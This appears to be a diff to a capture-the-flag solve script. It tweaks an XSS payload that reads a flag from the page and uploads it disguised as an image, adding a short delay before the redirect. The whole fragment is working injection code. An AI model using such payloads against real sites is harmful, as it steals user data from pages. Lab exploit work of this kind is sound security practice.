@@ -52,7 +52,7 @@ assert verified["verified"] is True
 
 proof_name = "web-flag-proof-" + uuid.uuid4().hex[:10] + ".jpg"
 details = (
-    f"""<img src=x onerror="(async()=>{{const flag=document.querySelector('h4').textContent.trim();const data=new FormData();data.append('file',new Blob([flag],{{type:'image/jpeg'}}),'{proof_name}');await fetch('/upload',{{method:'POST',body:data}});location.href='/dashboard';}})()">"""
+    f"""<img src=x onerror="(async()=>{{const flag=document.querySelector('h4').textContent.trim();const data=new FormData();data.append('file',new Blob([flag],{{type:'image/jpeg'}}),'{proof_name}');await fetch('/upload',{{method:'POST',body:data}});setTimeout(()=>{{location.href='/dashboard';}},250);}})()">"""
 )
 
 report = gql(
